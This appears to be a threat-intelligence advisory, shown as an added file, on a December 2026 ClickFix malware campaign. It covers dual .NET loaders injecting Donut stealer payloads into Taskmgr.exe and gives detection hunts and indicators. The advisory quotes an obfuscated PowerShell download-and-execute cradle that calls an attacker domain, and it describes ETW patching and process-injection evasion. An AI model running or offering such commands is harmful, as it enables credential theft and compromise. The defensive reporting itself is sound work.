@@ -1,0 +1,72 @@
+2026-12-23 (Wednesday): ClickFix Wave Uses Dual Reflective .NET Loaders to Inject Parallel Donut Payloads into Taskmgr.exe
+
+AUTHOR(S):
+
+- Tomer Sharabi, Akash Labade, Andrea Dsilva
+
+NOTES:
+
+- Between 2026-11-24 and 2026-12-10, Unit 42 tracked an active ClickFix wave in the wild.
+- Victims hit compromised websites and pasted obfuscated PowerShell into Windows Run (Win+R).
+- Redirectors offshoreboards[.]com and zyklonpop[.]com shifted from curl.exe to encoded irm cradles.
+- In observed activity, a PowerShell script from 185.141.216[.]219 loaded two builds of a .NET loader.
+- Both loaders fetched separate AES-256-CBC Donut payloads and injected into two Taskmgr.exe processes.
+- First Taskmgr.exe cleared ProcessInstrumentationCallback and connected over IPv6 to wolf7[.]tattoo.
+- Second Taskmgr.exe tried to patch ntdll.dll!EtwEventWrite and connected to 62.238.87[.]24:443.
+- Threat intel links wolf7[.]tattoo to RemusStealer and 62.238.87[.]24 to a Vidar-class stealer.
+- Running both Donut implants in parallel from one script expands on single-loader public reporting.
+
+DETAILS:
+
+- Observed Dual-Implant Execution Chain (2026-11-30):
+  -- explorer.exe launched powershell -E decoding to .('iE'+('a'|% *ce 97 120))(irm offshoreboards[.]com).
+  -- Child powershell.exe fetched 185.141.216[.]42:80 and a PowerShell loader script from 185.141.216[.]219:80.
+  -- Script XOR-decoded two builds of loader.exe in memory and invoked both via Reflection[.]Assembly[.]Load.
+  -- Loader 1 fetched /we/wev[.]enc, spawned suspended Taskmgr.exe, and injected Donut shellcode.
+  -- First Taskmgr.exe cleared ProcessInstrumentationCallback (set to 0) and connected to wolf7[.]tattoo (IPv6/443).
+  -- Loader 2 fetched /we/bkp/wev[.]enc, spawned a second Taskmgr.exe, and injected Donut shellcode.
+  -- Second Taskmgr.exe tried to patch ntdll.dll!EtwEventWrite, wrote TS_<8-hex>, and hit 62.238.87[.]24:443.
+  -- Second Taskmgr.exe also created a randomized staging directory under C:\ProgramData\<9-12 hex>.
+
+- Campaign Evolution & Related Public Analysis (2026-11-24 to 2026-12-10):
+  -- Early hits (2026-11-24 to 2026-11-25) used cmd.exe/curl.exe to stage %TEMP%\sfasf.ps1 from offshoreboards[.]com.
+  -- Later hits (2026-11-30 to 2026-12-10) shifted to encoded irm cradles on offshoreboards[.]com and zyklonpop[.]com.
+  -- Public threat intelligence (2026-12-19) tags wolf7[.]tattoo as RemusStealer C2.
+  -- Public single-loader analysis (2026-12-11) links 62.238.87[.]24:443 and TS_<8-hex> to a Vidar-class stealer.
+
+- Defenders can look for:
+  -- explorer.exe spawning powershell.exe with encoded irm cradles and Submit Request # padding in RunMRU.
+  -- powershell.exe spawning suspended Taskmgr.exe with remote RWX allocation and CreateRemoteThread injection.
+  -- Taskmgr.exe setting ProcessInstrumentationCallback, patching EtwEventWrite, or making outbound TCP/443 traffic.
+  -- Taskmgr.exe creating randomized C:\ProgramData\<hex> folders and HKCU\...\Explorer\TS_<8-hex> values.
+
+INDICATORS:
+
+SHA-256 hashes of observed reflective .NET loaders (2026-11-30):
+
+- aa2601dadeb10bd6bb8f8c4cf6b74ec00a7ee33f285ab6885bafb4ba058b3f16 (Loader 1, loader.exe; fetches /we/wev[.]enc)
+- 5a43f3ce9d1f46d6d251c2ee4fe8597b99afa3981db1295688316ad22945db1a (Loader 2, loader.exe; fetches /we/bkp/wev[.]enc)
+
+SHA-256 hashes of peer single-loader samples tied to 185.141.216[.]219 (2026-11-23):
+
+- 48d9187b6ec3245482c7e96bc5b0b8802c04a11a92f9cb8791813621ed5b690f (Peer .NET loader.exe)
+- 9f5065290b8d559554159c841bbdac3e9cf34429a98d538847a358341cb6da51 (Peer PowerShell loader script)
+
+Malicious redirector, staging, and C2 domains, URLs, and IP addresses:
+
+- offshoreboards[.]com (Compromised or attacker-controlled ClickFix redirector domain)
+- zyklonpop[.]com (ClickFix redirector domain)
+- wolf7[.]tattoo (Primary implant HTTPS C2 domain; RemusStealer)
+- 185.141.216[.]42 (ClickFix redirector IP hosting offshoreboards[.]com)
+- 185.141.216[.]219 (PowerShell loader and encrypted Donut payload staging server)
+- 62.238.87[.]24 (Secondary implant HTTPS C2 server, TCP/443; Vidar-class stealer; rented VPS)
+- hxxp[:]//offshoreboards[.]com (ClickFix redirector URL)
+- hxxp[:]//185.141.216[.]219/we/verification[.]vrf (PowerShell loader delivery URL; peer sandbox redirect)
+- hxxp[:]//185.141.216[.]219/we/wev[.]enc (Primary encrypted Donut payload URL)
+- hxxp[:]//185.141.216[.]219/we/bkp/wev[.]enc (Secondary encrypted Donut payload URL)
+
+File names, paths, and Registry keys:
+
+- %TEMP%\sfasf.ps1
+- C:\ProgramData\<9-12 hex>
+- HKCU\...\Explorer\TS_<8-hex>
